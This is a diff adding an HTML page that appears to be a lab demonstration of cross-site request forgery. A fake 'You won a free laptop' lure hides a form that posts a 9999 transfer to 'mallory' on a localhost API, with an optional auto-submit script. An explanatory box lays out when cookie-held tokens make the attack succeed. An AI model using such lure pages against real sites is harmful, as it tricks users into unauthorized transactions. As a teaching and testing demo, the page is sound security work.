@@ -1,0 +1,43 @@
+<!doctype html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>You won a prize!</title>
+  <style>
+    body { font-family: sans-serif; max-width: 640px; margin: 40px auto; }
+    button { font-size: 22px; padding: 12px 24px; background: #e91e63; color: #fff; border: 0; border-radius: 6px; cursor: pointer; }
+    .note { background: #fff3cd; padding: 10px; border-radius: 6px; font-size: 14px; margin-top: 30px; }
+    code { background: #eee; padding: 1px 4px; }
+  </style>
+</head>
+<body>
+  <h1>Congratulations! You won a free laptop</h1>
+  <p>Click the button to claim it.</p>
+
+  <form id="evil" method="POST" action="http://localhost:8083/api/transfer">
+    <input type="hidden" name="to" value="mallory">
+    <input type="hidden" name="amount" value="9999">
+    <button type="submit">Claim my prize</button>
+  </form>
+
+  <div class="note">
+    <b>What this page really does</b> (attacker origin: <code id="origin"></code>)<br>
+    A plain HTML form POST to <code>http://localhost:8083/api/transfer</code> with <code>to=mallory&amp;amount=9999</code>.
+    The page cannot read your JWT and cannot set an <code>Authorization</code> header. It relies only on the browser
+    automatically attaching the <code>ACCESS_TOKEN</code> cookie for <code>localhost</code>.
+    <ul>
+      <li>JWT in <b>Authorization header</b> (normal Angular login) &rarr; 401: nothing is auto-sent.</li>
+      <li>JWT in <b>cookie</b>, CSRF protection OFF &rarr; 200 TRANSFERRED (attack works).</li>
+      <li>JWT in <b>cookie</b>, CSRF protection ON &rarr; 403 CSRF token missing.</li>
+    </ul>
+    Add <code>?auto</code> to the URL to submit without a click.
+  </div>
+
+  <script>
+    document.getElementById('origin').textContent = location.origin;
+    if (location.search.indexOf('auto') >= 0) {
+      document.getElementById('evil').submit();
+    }
+  </script>
+</body>
+</html>
